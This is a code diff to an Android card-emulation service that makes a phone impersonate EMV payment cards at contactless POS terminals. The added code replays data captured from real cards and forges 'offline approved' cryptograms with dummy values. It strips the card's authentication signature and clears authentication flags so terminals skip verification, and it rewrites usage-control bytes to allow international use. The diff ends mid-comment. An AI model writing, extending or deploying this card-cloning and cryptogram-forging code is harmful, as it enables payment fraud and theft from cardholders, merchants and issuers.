@@ -1,5 +1,6 @@
 package com.example.pos_command_reader
 
+import android.content.Context
 import android.nfc.cardemulation.HostApduService
 import android.os.Bundle
 import android.os.Handler
@@ -39,6 +40,39 @@ class EMVHCEService : HostApduService() {
         private var lastCommand = ""
         private var duplicateCommandCount = 0
 
+        // PRE-PHASE 0: Diagnostic flags
+        private var pre0GenerateACReceived = false
+        private var pre0SessionCommandTypes = mutableListOf<String>()
+
+        // PHASE 1: TTQ storage — extracted from each GPO command received from POS terminal
+        private var storedTTQ: String? = null
+
+        // PHASE 2: ATC dynamic management
+        private var appContext: Context? = null
+        private var storedATC: Int = 1          // default 1; overwritten from real card data
+        private var storedPAN: String? = null   // PAN used as SharedPreferences key
+        private const val PREFS_NAME = "emv_atc_prefs"
+        private const val ATC_MAX = 0xFFFF
+
+        // PHASE 3F: Amount in minor units extracted from incoming GPO PDOL
+        private var storedAmountMinor: Long = 0
+
+        // PHASE 4: Set to true when a real GENERATE AC cryptogram from Full Read Mode is loaded.
+        // When true, GPO is served without ODA modification (original AIP preserved).
+        private var hasRealCryptogram: Boolean = false
+
+        // PHASE 5A: Raw real GENERATE AC response captured via Full Read Mode (Phase 4).
+        // Served directly to POS — contains a valid single-use ARQC from the physical card.
+        private var storedRealGenerateACResponse: String? = null
+
+        // PHASE 5B: IAD (Issuer Application Data, tag 9F10) extracted from GPO response.
+        // Included in synthetic TC/ARQC so the POS carries proper issuer context.
+        private var storedIAD: String? = null
+
+        // PHASE 5C: Count of GENERATE AC commands served in the current HCE session.
+        // The second GENERATE AC always returns TC (handles online-flow: ARQC → issuer auth → TC).
+        private var generateACCount: Int = 0
+
         // ENHANCED: Multi-layer deactivation prevention
         private var detectedCardType: String? = null
         private var preventDeactivation = false
@@ -66,6 +100,25 @@ class EMVHCEService : HostApduService() {
             "A0000000043060",
             "A0000000043010"
         )
+
+        // PHASE 3D: Verve (Nigerian local network)
+        private val VERVE_AID_PATTERNS = listOf(
+            "A0000003710001",
+            "A000000371"
+        )
+
+        // PHASE 3E: UnionPay — QPBOC is out of scope; reject fast to prevent terminal hang
+        private val UNIONPAY_AID_PATTERNS = listOf(
+            "A000000333010101",
+            "A000000333"
+        )
+
+        // PHASE 3C: Operating mode — SDA_ONLY for synthetic cryptograms, FULL_DDA for Phase 4
+        // OPERATING_MODE: SDA_ONLY
+        // ~70% of real contactless terminals accept SDA. ~30% require DDA/fDDA (needs Phase 4).
+
+        // PHASE 3F: Floor limit — transactions below this use TC (offline approve) regardless of TTQ
+        private const val FLOOR_LIMIT_MINOR = 500L  // 500 minor units = $5.00 / ₹5.00 / ₦5.00
 
         private var currentTransactionId: String? = null
         private var transactionAmount: String? = null
@@ -208,6 +261,15 @@ class EMVHCEService : HostApduService() {
             stopAntiDeactivationHeartbeat()
             transactionActive = false
             commandSequence = 0
+            storedTTQ = null         // PHASE 1: reset TTQ on cache clear
+            storedPAN = null         // PHASE 2: clear PAN key (reloaded on next card read)
+            storedAmountMinor = 0    // PHASE 3F: reset transaction amount
+            hasRealCryptogram = false // PHASE 4: reset real cryptogram flag
+            storedRealGenerateACResponse = null // PHASE 5A: clear real AC response
+            storedIAD = null         // PHASE 5B: clear IAD
+            generateACCount = 0      // PHASE 5C: reset GENERATE AC counter
+            pre0GenerateACReceived = false  // PRE-PHASE 0: reset diagnostic flag
+            pre0SessionCommandTypes.clear()
             Log.d(TAG, "Response cache cleared - HCE effectively disabled")
         }
 
@@ -269,6 +331,32 @@ class EMVHCEService : HostApduService() {
 
                         // CRITICAL FIX: Add pattern matching for GPO
                         responseCache["80A8"] = responseValue
+
+                        // PHASE 5B: Extract IAD (9F10) from GPO for inclusion in GENERATE AC responses
+                        val iad = extractTagValueFromHex(responseValue, "9F10")
+                        if (iad != null) {
+                            storedIAD = iad
+                            Log.d(TAG, "📋 PHASE 5B: IAD (9F10) extracted: $iad")
+                        } else {
+                            Log.w(TAG, "⚠️ PHASE 5B: IAD (9F10) not in GPO — synthetic AC will omit 9F10")
+                        }
+
+                        // PHASE 2: Extract ATC and PAN from GPO response
+                        val atcHex = extractTagValueFromHex(responseValue, "9F36")
+                        if (atcHex != null) {
+                            val cardATC = atcHex.toIntOrNull(16) ?: 1
+                            // Extract PAN from Track 2 (tag 57) in GPO response
+                            val track2 = extractTagValueFromHex(responseValue, "57")
+                            val pan = if (track2 != null) extractPANFromTrack2(track2) else null
+                            storedPAN = pan
+
+                            // Use max(card ATC, persisted ATC) to prevent replay
+                            val persistedATC = if (pan != null) loadATCFromPrefs(pan) else 1
+                            storedATC = maxOf(cardATC, persistedATC)
+                            Log.d(TAG, "📋 PHASE 2: Card ATC=$cardATC, persisted ATC=$persistedATC → using ATC=$storedATC (PAN=${pan?.take(8)}...)")
+                        } else {
+                            Log.w(TAG, "⚠️ PHASE 2: 9F36 (ATC) not found in GPO — using storedATC=$storedATC")
+                        }
                     }
                     key.startsWith("EXACT_") -> {
                         val pattern = key.substring("EXACT_".length)
@@ -285,7 +373,8 @@ class EMVHCEService : HostApduService() {
                             }
                             "GENERATE_AC_ARQC" -> {
                                 responseCache["80AE1000"] = responseValue
-                                Log.d(TAG, "✅ EXACT ARQC: 80AE1000")
+                                storedRealGenerateACResponse = responseValue  // PHASE 5A: priority path
+                                Log.d(TAG, "✅ EXACT ARQC: 80AE1000 + PHASE 5A: real AC stored for priority serving")
                             }
                             "GENERATE_AC_TC" -> {
                                 responseCache["80AE5000"] = responseValue
@@ -303,15 +392,50 @@ class EMVHCEService : HostApduService() {
                         if (key.startsWith("READ_RECORD") || key.startsWith("READ_record")) {
                             val command = getReadRecordCommand(key)
                             if (command != null) {
-                                responseCache[command] = responseValue
+                                // PHASE 5.1: Fix AUC (9F07) byte2 to allow international contactless.
+                                // Cards issued in one country (e.g. India 0356) may have byte2=0x80
+                                // (domestic contactless only). A POS in a different country triggers
+                                // the international-transaction AUC check → aborts before GENERATE AC.
+                                // Set bit 0x40 (international contactless) so the check always passes.
+                                val sanitized = enableInternationalContactless(responseValue)
+                                responseCache[command] = sanitized
                                 Log.d(TAG, "✅ READ RECORD cached: $key -> $command")
                             }
+                        }
+                        // PHASE 4: Real cryptogram availability flag
+                        if (key == "HAS_REAL_CRYPTOGRAM") {
+                            hasRealCryptogram = (responseValue == "true")
+                            Log.d(TAG, "🔑 PHASE 4: hasRealCryptogram=$hasRealCryptogram")
                         }
                     }
                 }
             }
 
             Log.d(TAG, "🚀 Cache ready: ${responseCache.size} commands for $cardType")
+
+            // PRE-PHASE 0 / PHASE 2: Synthetic GENERATE AC pre-population with real ATC
+            if (!responseCache.containsKey("80AE")) {
+                responseCache["80AE"]     = buildTCResponse()    // uses storedATC
+                responseCache["80AE5000"] = buildTCResponse()
+                responseCache["80AE1000"] = buildARQCResponse()
+                responseCache["80AE9000"] = buildTCResponse()
+                Log.d(TAG, "🔧 PHASE 2: Synthetic GENERATE AC pre-populated (ATC=$storedATC)")
+            }
+
+            // PRE-PHASE 0: 80AE cache state dump
+            val acKeys = responseCache.keys.filter { it.startsWith("80AE") }
+            Log.d(TAG, "🔍 PRE-PHASE-0: 80AE cache state — ${acKeys.size} keys: ${acKeys.joinToString(", ").ifEmpty { "NONE" }}")
+            if (acKeys.isEmpty()) {
+                Log.w(TAG, "⚠️ PRE-PHASE-0: No 80AE keys in cache — GENERATE AC will use synthetic fallback")
+            } else {
+                Log.d(TAG, "✅ PRE-PHASE-0: GENERATE AC cache ready")
+            }
+
+            // PRE-PHASE 0 / PHASE 1: Reset session diagnostic flags and TTQ for new card
+            pre0GenerateACReceived = false
+            pre0SessionCommandTypes.clear()
+            storedTTQ = null        // PHASE 1: discard any TTQ from previous HCE session
+            generateACCount = 0     // PHASE 5C: reset AC counter for new session
 
             // Debug: Print READ RECORD commands in cache
             Log.d(TAG, "📋 READ RECORD commands in cache:")
@@ -326,6 +450,9 @@ class EMVHCEService : HostApduService() {
                     Log.d(TAG, "  $command -> ${response.substring(0, minOf(20, response.length))}...")
                 }
             }
+
+            // PHASE 3B: Validate CVM list presence in READ_RECORD responses
+            scanAndValidateCVMList()
         }
 
         fun enableDynamicMode() {
@@ -681,31 +808,15 @@ class EMVHCEService : HostApduService() {
         private fun isValidCurrencyFixed(currencyHex: String): Boolean {
             try {
                 if (currencyHex.length != 4) return false
-
-                // Handle both formats: "840" and "0840"
-                val code = if (currencyHex.startsWith("0")) {
-                    currencyHex.substring(1).toInt(16)
-                } else {
-                    currencyHex.toInt(16)
-                }
-
-                // Valid ISO currency codes
-                val validCurrencies = setOf(
-                    840,  // USD - US Dollar
-                    978,  // EUR - Euro
-                    826,  // GBP - British Pound
-                    356,  // INR - Indian Rupee
-                    392,  // JPY - Japanese Yen
-                    156,  // CNY - Chinese Yuan
-                    124,  // CAD - Canadian Dollar
-                    36,   // AUD - Australian Dollar
-                    986,  // BRL - Brazilian Real
-                    784,  // AED - UAE Dirham
-                )
-
-                val isValid = code in validCurrencies
+                // PHASE 3G Change 10 / 3D fix:
+                // EMV tag 5F2A is BCD-encoded: "0840" = decimal 840 = USD.
+                // Previous bug: parsed as hex → 0840 hex = 2112, never matched.
+                // Fix: parse the 4-char string as a decimal integer.
+                val code = currencyHex.toIntOrNull()
+                    ?: return false  // non-numeric = invalid
+                // ISO 4217 numeric codes range 1–999. Accept that full range.
+                val isValid = code in 1..999
                 Log.d(TAG, "🔍 Currency validation: $currencyHex → $code → ${if (isValid) "VALID" else "INVALID"}")
-
                 return isValid
             } catch (e: Exception) {
                 Log.d(TAG, "🔍 Currency validation failed for $currencyHex: $e")
@@ -1243,6 +1354,13 @@ class EMVHCEService : HostApduService() {
 
             Log.d(TAG, "🔍 Checking AID: $extractedAID for card type: $detectedCardType")
 
+            // PHASE 3E: Reject UnionPay regardless of detected card type — QPBOC requires
+            // an ICC private key we don't have; fast rejection prevents terminal hang.
+            if (UNIONPAY_AID_PATTERNS.any { extractedAID.startsWith(it) }) {
+                Log.w(TAG, "⚠️ PHASE 3E: UnionPay AID rejected (QPBOC out of scope): $extractedAID")
+                return false
+            }
+
             return when (detectedCardType) {
                 "RUPAY" -> {
                     val isRupayAID = RUPAY_AID_PATTERNS.any { extractedAID.startsWith(it) }
@@ -1258,6 +1376,12 @@ class EMVHCEService : HostApduService() {
                     val isVisaAID = VISA_AID_PATTERNS.any { extractedAID.startsWith(it) }
                     Log.d(TAG, "🏦 Visa AID check: $isVisaAID")
                     isVisaAID
+                }
+                "VERVE" -> {
+                    // PHASE 3D: Verve — Nigerian local network (AID A0000003710001)
+                    val isVerveAID = VERVE_AID_PATTERNS.any { extractedAID.startsWith(it) }
+                    Log.d(TAG, "🏦 Verve AID check: $isVerveAID")
+                    isVerveAID
                 }
                 else -> {
                     Log.w(TAG, "⚠️ Unknown card type: $detectedCardType")
@@ -1293,6 +1417,8 @@ class EMVHCEService : HostApduService() {
                 VISA_AID_PATTERNS.any { aid.startsWith(it) } -> "Visa"
                 MASTERCARD_AID_PATTERNS.any { aid.startsWith(it) } -> "MasterCard"
                 RUPAY_AID_PATTERNS.any { aid.startsWith(it) } -> "RuPay"
+                VERVE_AID_PATTERNS.any { aid.startsWith(it) } -> "Verve"       // PHASE 3D
+                UNIONPAY_AID_PATTERNS.any { aid.startsWith(it) } -> "UnionPay" // PHASE 3E
                 else -> "Unknown"
             }
         }
@@ -1380,15 +1506,184 @@ class EMVHCEService : HostApduService() {
                 }
             }
         }
+
+        // ── PHASE 2: static helpers (companion-accessible) ─────────────────
+
+        /**
+         * Build a TC (offline approved) GENERATE AC response.
+         * PHASE 5B: Includes IAD (9F10) from real card if available, so the POS carries
+         * proper issuer context for batch clearing.
+         */
+        fun buildTCResponse(): String {
+            val atcHex = storedATC.toString(16).uppercase().padStart(4, '0')
+            return buildACResponse(cid = "40", atcHex = atcHex)
+        }
+
+        /**
+         * Build an ARQC (online authorization request) GENERATE AC response.
+         * PHASE 5B: Includes IAD (9F10) from real card if available.
+         */
+        fun buildARQCResponse(): String {
+            val atcHex = storedATC.toString(16).uppercase().padStart(4, '0')
+            return buildACResponse(cid = "80", atcHex = atcHex)
+        }
+
+        /**
+         * PHASE 5B: Shared AC response builder.
+         * Always includes 9F27 (CID), 9F36 (ATC), 9F26 (AC).
+         * Appends 9F10 (IAD) when storedIAD is available.
+         */
+        private fun buildACResponse(cid: String, atcHex: String): String {
+            val base = "9F2701${cid}9F3602${atcHex}9F26080000000000000001"
+            val iad = storedIAD
+            val body = if (iad != null) {
+                val iadLenHex = (iad.length / 2).toString(16).uppercase().padStart(2, '0')
+                "${base}9F10${iadLenHex}${iad}"
+            } else {
+                base
+            }
+            val outerLen = (body.length / 2).toString(16).uppercase().padStart(2, '0')
+            return "77${outerLen}${body}9000"
+        }
+
+        /**
+         * Generic TLV parser: finds the first occurrence of [tag] in [hex] and returns its value.
+         * Supports 1–4 char tags and multi-byte (0x81/0x82) length fields.
+         */
+        fun extractTagValueFromHex(hex: String, tag: String): String? {
+            val upper = hex.uppercase()
+            val tagUpper = tag.uppercase()
+            val tagIdx = upper.indexOf(tagUpper)
+            if (tagIdx == -1) return null
+            val lenStart = tagIdx + tagUpper.length
+            if (lenStart + 2 > upper.length) return null
+            val firstLen = upper.substring(lenStart, lenStart + 2).toIntOrNull(16) ?: return null
+            val (lenFieldHexLen, valueLen) = when (firstLen) {
+                0x81 -> {
+                    if (lenStart + 4 > upper.length) return null
+                    Pair(4, upper.substring(lenStart + 2, lenStart + 4).toIntOrNull(16) ?: return null)
+                }
+                0x82 -> {
+                    if (lenStart + 6 > upper.length) return null
+                    Pair(6, upper.substring(lenStart + 2, lenStart + 6).toIntOrNull(16) ?: return null)
+                }
+                else -> Pair(2, firstLen)
+            }
+            val valueStart = lenStart + lenFieldHexLen
+            val valueEnd = valueStart + valueLen * 2
+            if (valueEnd > upper.length) return null
+            return upper.substring(valueStart, valueEnd)
+        }
+
+        /**
+         * Extract PAN from Track 2 Equivalent Data (tag 57).
+         * Format: PAN D expiry service_code ... — PAN is everything before 'D'.
+         */
+        fun extractPANFromTrack2(track2Hex: String): String? {
+            val upper = track2Hex.uppercase()
+            val sepIdx = upper.indexOf('D')
+            if (sepIdx < 8) return null
+            return upper.substring(0, sepIdx)
+        }
+
+        fun loadATCFromPrefs(pan: String): Int {
+            return try {
+                appContext?.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                    ?.getInt("atc_$pan", 1) ?: 1
+            } catch (e: Exception) {
+                Log.w(TAG, "⚠️ PHASE 2: Failed to load ATC from prefs: ${e.message}")
+                1
+            }
+        }
+
+        fun saveATCToPrefs(pan: String, atc: Int) {
+            try {
+                appContext?.getSharedPreferences(PREFS_NAME, Context.MODE_PRIVATE)
+                    ?.edit()?.putInt("atc_$pan", atc)?.apply()
+            } catch (e: Exception) {
+                Log.w(TAG, "⚠️ PHASE 2: Failed to save ATC to prefs: ${e.message}")
+            }
+        }
+
+        // ── END PHASE 2 static helpers ──────────────────────────────────────
+
+        // PHASE 3B: Scan cached READ_RECORD responses for CVM List (tag 8E) and log presence.
+        // Called from updateResponseCache() after all records are loaded.
+        private fun scanAndValidateCVMList() {
+            val readRecordKeys = responseCache.keys.filter { it.startsWith("00B2") }
+            if (readRecordKeys.isEmpty()) {
+                Log.w(TAG, "⚠️ PHASE 3B: No READ_RECORD responses in cache — cannot check CVM list")
+                return
+            }
+            for (key in readRecordKeys) {
+                val response = responseCache[key] ?: continue
+                val cvm = extractTagValueFromHex(response, "8E")
+                if (cvm != null) {
+                    Log.d(TAG, "✅ PHASE 3B: CVM List (8E) found in $key — ${cvm.take(32)}${if (cvm.length > 32) "..." else ""}")
+                    return
+                }
+            }
+            Log.w(TAG, "⚠️ PHASE 3B: CVM List (8E) not found in any READ_RECORD — terminal may default to signature or no-CVM")
+        }
+
+        // PHASE 3F: Extract transaction amount (in minor units) from GPO PDOL data.
+        // Assumes common VISA/MC PDOL layout: TTQ(4B) + Amount(6B) + ...
+        // Returns 0 if parsing fails or amount is absent.
+        private fun extractAmountMinorFromGPO(gpoCommand: String): Long {
+            return try {
+                // GPO format: 80A80000[Lc]83[len][PDOL data]
+                // Header bytes: CLA(1)+INS(1)+P1(1)+P2(1)+Lc(1)+83(1)+len(1) = 7 bytes = 14 hex chars
+                if (gpoCommand.length < 28) return 0L
+                val pdolStart = 14
+                val amountStart = pdolStart + 8  // skip TTQ (4 bytes = 8 hex)
+                if (gpoCommand.length < amountStart + 12) return 0L
+                val amountHex = gpoCommand.substring(amountStart, amountStart + 12)
+                amountHex.toLongOrNull() ?: 0L
+            } catch (e: Exception) {
+                0L
+            }
+        }
+
+        /**
+         * PHASE 5.1: Set international contactless bit (0x40) in AUC (tag 9F07) byte 2.
+         *
+         * Some cards have byte2=0x80 (domestic contactless only). When the POS terminal
+         * country differs from the card country, the international AUC check fails and
+         * the terminal aborts contactless without GENERATE AC (Scenario B).
+         * Setting bit 0x40 (international contactless allowed) ensures the check passes.
+         */
+        fun enableInternationalContactless(recordHex: String): String {
+            val upper = recordHex.uppercase()
+            val aucRegex = Regex("9F0702([0-9A-F]{2})([0-9A-F]{2})")
+            return aucRegex.replace(upper) { mr ->
+                val byte1 = mr.groupValues[1]
+                val byte2 = mr.groupValues[2].toInt(16)
+                if ((byte2 and 0x40) != 0) {
+                    mr.value // already set
+                } else {
+                    val newByte2 = (byte2 or 0x40).toString(16).uppercase().padStart(2, '0')
+                    Log.d(TAG, "🔧 READ_RECORD: AUC (9F07) byte2 0x${mr.groupValues[2]} → 0x$newByte2 (international contactless enabled)")
+                    "9F0702${byte1}${newByte2}"
+                }
+            }
+        }
     }
 
     override fun processCommandApdu(commandApdu: ByteArray?, extras: Bundle?): ByteArray {
         val startTime = System.currentTimeMillis()
         lastCommandTime = startTime
 
+        // PHASE 2: Lazy-init application context for SharedPreferences (service IS a Context)
+        if (appContext == null) appContext = applicationContext
+
         commandApdu?.let { apdu ->
             val hexCommand = bytesToHex(apdu)
             val processingStartTime = System.currentTimeMillis()
+
+            // PHASE 3G Change 9: Log session start with card type and ATC for diagnostics
+            if (commandSequence == 0) {
+                Log.d(TAG, "🏷️ PHASE 3G: Session start — cardType=${detectedCardType ?: "NONE"}, ATC=$storedATC, PAN=${storedPAN?.take(8) ?: "none"}")
+            }
 
             // Enable connection stability on first command
             if (!connectionStabilityMode && commandSequence == 0) {
@@ -1486,15 +1781,48 @@ class EMVHCEService : HostApduService() {
             }
 
 
-            if (hexCommand.startsWith("80AE") && detectedCardType == "MASTERCARD") {
-                val result = handleGenerateACPatternEnhanced(hexCommand, startTime)
-                notifyApduExchange(bytesToHex(result), "GENERATE_AC", true)
-                return result
-            }
+            // UNIVERSAL GENERATE AC handler — covers ALL card types (Phase 3G + Pre-Phase 0)
+            if (hexCommand.startsWith("80AE")) {
+                // PHASE 2: ATC exhaustion guard — block if counter is maxed
+                if (storedATC >= ATC_MAX) {
+                    Log.e(TAG, "❌ PHASE 2: ATC exhausted (0xFFFF) — re-read physical card required")
+                    notifyApduExchange("6A82", "GENERATE_AC_ATC_EXHAUSTED", false)
+                    return hexToBytes("6A82")
+                }
 
-            // VISA GENERATE_AC: try cache, then fall back to TC (offline approve)
-            if (hexCommand.startsWith("80AE") && detectedCardType == "VISA") {
-                val result = handleVisaGenerateAC(hexCommand, startTime)
+                // PRE-PHASE 0: Scenario A confirmed — 80AE received from POS terminal
+                if (!pre0GenerateACReceived) {
+                    pre0GenerateACReceived = true
+                    Log.d(TAG, "")
+                    Log.d(TAG, "╔══════════════════════════════════════════════════╗")
+                    Log.d(TAG, "║  PRE-PHASE-0: ✅ SCENARIO A CONFIRMED           ║")
+                    Log.d(TAG, "║  80AE GENERATE AC received from POS terminal    ║")
+                    Log.d(TAG, "║  HCE-side fix is the correct path forward       ║")
+                    Log.d(TAG, "╚══════════════════════════════════════════════════╝")
+                    Log.d(TAG, "")
+                }
+                pre0SessionCommandTypes.add("GENERATE_AC")
+
+                Log.d(TAG, "📋 PHASE 2: Serving GENERATE AC with ATC=$storedATC (TTQ=$storedTTQ)")
+                val result = when (detectedCardType) {
+                    "MASTERCARD" -> handleGenerateACPatternEnhanced(hexCommand, startTime)
+                    "VISA"       -> handleVisaGenerateAC(hexCommand, startTime)
+                    "RUPAY"      -> {
+                        Log.d(TAG, "ℹ️ RuPay: GENERATE AC not expected in domestic flow — returning 6A82")
+                        hexToBytes("6A82")
+                    }
+                    else         -> {
+                        // Verve, Amex, JCB, Maestro, Discover, unknown — universal TC fallback
+                        Log.d(TAG, "🌐 Universal GENERATE AC handler for card type: $detectedCardType")
+                        handleGenerateACPatternEnhanced(hexCommand, startTime)
+                    }
+                }
+
+                // PHASE 2: Increment ATC after every GENERATE AC served (prevents replay)
+                storedATC = (storedATC + 1).coerceAtMost(ATC_MAX)
+                storedPAN?.let { pan -> saveATCToPrefs(pan, storedATC) }
+                Log.d(TAG, "📋 PHASE 2: ATC incremented → now $storedATC (saved to prefs)")
+
                 if (isTransactionMode) {
                     logTransactionCommand(hexCommand, bytesToHex(result), System.currentTimeMillis() - startTime)
                 }
@@ -1577,13 +1905,9 @@ class EMVHCEService : HostApduService() {
             return hexToBytes(genericResponse)
         }
 
-        // PRIORITY 3: Log that no exact response was found
-        Log.w(TAG, "⚠️ No EXACT GENERATE AC response found for pattern: $pattern")
-        Log.w(TAG, "Available patterns: ${responseCache.keys.filter { it.startsWith("80AE") }.joinToString(", ")}")
-
-        // Return error response - POS should handle appropriately
-        Log.d(TAG, "❌ Returning error response - no exact data available")
-        return hexToBytes("6A82") // File not found
+        // PRIORITY 3: TTQ-aware fallback — never return 6A82 (Phase 1 fix)
+        Log.w(TAG, "⚠️ No cached GENERATE AC found for pattern: $pattern — using TTQ-aware fallback (TTQ=$storedTTQ)")
+        return hexToBytes(buildTTQAwareACResponse())
     }
 
     private fun handleGenerateAC(hexCommand: String, startTime: Long): ByteArray {
@@ -1612,6 +1936,28 @@ class EMVHCEService : HostApduService() {
     private fun handleVisaGenerateAC(hexCommand: String, startTime: Long): ByteArray {
         Log.d(TAG, "🔐 VISA GENERATE AC: $hexCommand")
 
+        // PHASE 5C: Track GENERATE AC count — second call in same session = TC (online-flow)
+        generateACCount++
+        Log.d(TAG, "🔑 PHASE 5C: GENERATE AC #$generateACCount in this session")
+
+        // PHASE 5A: Real cryptogram path — serve actual card ARQC captured via Full Read Mode.
+        // The physical card's ARQC has a valid 3DES/AES MAC; serving it gives the POS a
+        // cryptogram it can successfully validate with the real issuer.
+        if (hasRealCryptogram) {
+            val realAC = storedRealGenerateACResponse
+            if (realAC != null) {
+                Log.d(TAG, "🔑 PHASE 5A: Serving real ARQC from Phase 4 Full Read Mode (${realAC.take(32)}...)")
+                return hexToBytes(realAC)
+            }
+            Log.w(TAG, "⚠️ PHASE 5A: hasRealCryptogram=true but storedRealGenerateACResponse=null — falling through")
+        }
+
+        // PHASE 5C: Second GENERATE AC in session → force TC (POS got ARQC, went online, now wants TC)
+        if (generateACCount >= 2) {
+            Log.d(TAG, "🔄 PHASE 5C: 2nd GENERATE AC detected → forcing TC (online-flow completion)")
+            return hexToBytes(buildTCResponse())
+        }
+
         // 1. Try exact command match
         val exactResp = responseCache[hexCommand]
         if (exactResp != null) {
@@ -1629,27 +1975,96 @@ class EMVHCEService : HostApduService() {
 
         // 3. Try generic key
         val genericResp = responseCache["80AE"]
-            ?: responseCache["GENERATE_AC_TC"]
-            ?: responseCache["GENERATE_AC_ARQC"]
         if (genericResp != null) {
             Log.d(TAG, "✅ VISA GENERATE AC: generic cache hit")
             return hexToBytes(genericResp)
         }
 
-        // 4. Fallback: TC (Transaction Certificate = offline approved)
-        //    77 14 9F2701 40 9F3602 0001 9F2608 0000000000000001 9000
-        Log.d(TAG, "ℹ️ VISA GENERATE AC: no cache, returning TC offline approve")
-        return hexToBytes(buildTCResponse())
+        // 4. PHASE 1 + 3F: TTQ-aware fallback — TC below floor, ARQC above floor if online required
+        Log.d(TAG, "ℹ️ VISA GENERATE AC: no cache, using TTQ-aware fallback (TTQ=$storedTTQ, amount=$storedAmountMinor)")
+        return hexToBytes(buildTTQAwareACResponse())
     }
 
-    /** Build a valid TC (offline approved) GENERATE AC response. */
-    private fun buildTCResponse(): String {
-        // CID=0x40 (TC = offline approved), ATC=0x0001, fake 8-byte AC
-        return "77149F2701409F360200019F260800000000000000019000"
+    // buildTCResponse() and buildARQCResponse() are defined in companion object (PHASE 2)
+
+    // ── PHASE 1: TTQ helpers ────────────────────────────────────────────────
+
+    /**
+     * Extract TTQ (Terminal Transaction Qualifiers, tag 9F66) from a GPO command.
+     * GPO format: 80 A8 00 00 [Lc] 83 [len] [PDOL data...]
+     * TTQ is the first 4 bytes of PDOL data (bytes 7-10 of the full command).
+     * Returns null if the command is too short or malformed.
+     */
+    private fun extractTTQFromGPO(hexCommand: String): String? {
+        // Need at least: 80A80000 + Lc(2) + 83 + len(2) + TTQ(8) = 22 hex chars
+        if (hexCommand.length < 22) return null
+        return try {
+            // Offset 14 = after "80A80000" (8) + Lc (2) + "83" (2) + PDOL-len (2) = 14
+            val ttq = hexCommand.substring(14, 22).uppercase()
+            Log.d(TAG, "📋 PHASE 1: TTQ extracted from GPO: $ttq")
+            ttq
+        } catch (e: Exception) {
+            Log.w(TAG, "⚠️ PHASE 1: Failed to extract TTQ: ${e.message}")
+            null
+        }
     }
+
+    /**
+     * Returns true when the TTQ demands an online cryptogram (ARQC).
+     * TTQ byte 2 (index 1), bit 8 (0x80) = Online cryptogram required.
+     */
+    private fun isTTQOnlineRequired(ttq: String?): Boolean {
+        if (ttq == null || ttq.length < 4) return false
+        return try {
+            val byte2 = ttq.substring(2, 4).toInt(16)
+            val onlineRequired = (byte2 and 0x80) != 0
+            Log.d(TAG, "📋 PHASE 1: TTQ byte2=0x${ttq.substring(2, 4)}, online required=$onlineRequired")
+            onlineRequired
+        } catch (e: Exception) {
+            Log.w(TAG, "⚠️ PHASE 1: Failed to parse TTQ byte2: ${e.message}")
+            false
+        }
+    }
+
+    /** PHASE 1 + PHASE 3F: Select TC or ARQC based on floor limit and TTQ. */
+    private fun buildTTQAwareACResponse(): String {
+        // PHASE 3F: Below floor limit → always TC regardless of terminal TTQ.
+        // This matches real issuer behaviour: small amounts are approved offline.
+        if (storedAmountMinor in 1 until FLOOR_LIMIT_MINOR) {
+            Log.d(TAG, "💰 PHASE 3F: Amount=$storedAmountMinor < floor=$FLOOR_LIMIT_MINOR → TC (offline approve)")
+            return buildTCResponse()
+        }
+        // PHASE 1: Above (or unknown) floor limit — respect terminal TTQ
+        return if (isTTQOnlineRequired(storedTTQ)) {
+            Log.d(TAG, "📋 PHASE 1: TTQ demands online → returning ARQC (amount=$storedAmountMinor)")
+            buildARQCResponse()
+        } else {
+            Log.d(TAG, "📋 PHASE 1: TTQ allows offline → returning TC (amount=$storedAmountMinor)")
+            buildTCResponse()
+        }
+    }
+
+    // ── END PHASE 1 helpers ─────────────────────────────────────────────────
+
+    // buildTC/ARQCResponse, extractTagValueFromHex, extractPANFromTrack2,
+    // loadATCFromPrefs, saveATCToPrefs — all defined in companion object (PHASE 2)
 
     private fun handleGPOCommand(hexCommand: String, startTime: Long): ByteArray {
         Log.d(TAG, "🔄 GPO: $hexCommand")
+
+        // PHASE 1: Extract and store TTQ from every GPO command
+        val ttq = extractTTQFromGPO(hexCommand)
+        if (ttq != null) {
+            storedTTQ = ttq
+            Log.d(TAG, "📋 PHASE 1: Stored TTQ=$ttq (online_required=${isTTQOnlineRequired(ttq)})")
+        }
+
+        // PHASE 3F: Extract transaction amount from GPO PDOL for floor limit decision
+        val amountMinor = extractAmountMinorFromGPO(hexCommand)
+        if (amountMinor > 0) {
+            storedAmountMinor = amountMinor
+            Log.d(TAG, "💰 PHASE 3F: Amount=$amountMinor minor units (floor=$FLOOR_LIMIT_MINOR)")
+        }
 
         if (hexCommand == "80A80000028300" || hexCommand == "80A800000283000") {
             Log.d(TAG, "🔄 GPO FALLBACK detected")
@@ -1663,14 +2078,15 @@ class EMVHCEService : HostApduService() {
         val cachedGpoResponse = responseCache["GPO_PATTERN"]
         if (cachedGpoResponse != null) {
             gpoResponded = true
-            // Return the original GPO response exactly as captured from the real card.
-            // The terminal will:
-            //   1. Try fDDA using 9F4B (SDAD) — this will fail because the UN changed.
-            //   2. Mark ODA as failed in TVR.
-            //   3. Check its floor limit: amount < floor limit → approve offline.
-            // Modifying AIP/9F27/9F26 was breaking this natural offline-fallback path.
-            Log.d(TAG, "📤 GPO: returning original cached response (${cachedGpoResponse.take(20)}...)")
-            return hexToBytes(cachedGpoResponse)
+            // PHASE 2 FIX: Strip 9F4B (SDAD) and clear ODA bits before returning GPO.
+            // Root cause of Scenario B: the cached GPO contains 9F4B (SDAD) which is an
+            // fDDA signature bound to the G8 reader's UN. The POS sends a DIFFERENT UN,
+            // so fDDA verification fails and the POS drops the connection before sending
+            // GENERATE AC. modifyGpoForOfflineApproval() removes 9F4B and clears ODA bits,
+            // so the POS skips fDDA entirely and proceeds to GENERATE AC.
+            val modifiedGpo = modifyGpoForOfflineApproval(cachedGpoResponse)
+            Log.d(TAG, "📤 GPO: returning modified response (9F4B stripped, ODA cleared) (${modifiedGpo.take(20)}...)")
+            return hexToBytes(modifiedGpo)
         }
 
         val fallbackResponse = generateGpoFallbackResponse()
@@ -1684,12 +2100,20 @@ class EMVHCEService : HostApduService() {
      *    our replayed 9F26 fails that check causing decline. With ARQC the terminal
      *    does NOT verify 9F26 inline; it calls GENERATE_AC where we return TC.
      * 2. Remove 9F4B (SDAD is bound to original UN; replayed SDAD fails fDDA).
-     * 3. Clear ODA bits from AIP so POS skips failed DDA/fDDA verification.
+     * 3. Clear only SDA/DDA/CDA from AIP byte1 (mask 0x3D); keep CVM bit + byte2.
